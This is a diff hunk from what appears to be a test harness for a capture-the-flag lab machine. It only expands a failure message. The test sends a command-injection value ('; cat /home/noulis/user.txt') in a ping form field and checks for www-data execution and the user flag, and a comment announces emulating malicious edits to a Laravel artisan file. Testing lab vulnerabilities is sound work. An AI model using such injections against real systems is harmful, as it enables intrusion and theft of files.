@@ -47,7 +47,7 @@ normal=http.post(BASE+"/welcome.php",data={"command":"ping -c 1","host":"127.0.0
 demand(normal.status_code==200 and ("bytes from" in normal.text.lower() or "min/avg" in normal.text.lower()),"Real ping unavailable")
 cmd=http.post(BASE+"/welcome.php",data={"command":"id","host":"; cat /home/noulis/user.txt"},timeout=12)
 demand(cmd.status_code==200 and "uid=33(www-data)" in cmd.text and FLAGS["user"] in cmd.text,
-       "Actual www-data command injection or User Flag missing")
+       f"Actual www-data command injection or User Flag missing: HTTP {cmd.status_code}, UID visible={'uid=33(www-data)' in cmd.text}, expected flag visible={FLAGS['user'] in cmd.text}")
 print("PASS 03: system ping and PHP exec argument injection; www-data gets User Flag",flush=True)
 
 # Emulate malicious editing of the real Laravel artisan PHP file through www-data.
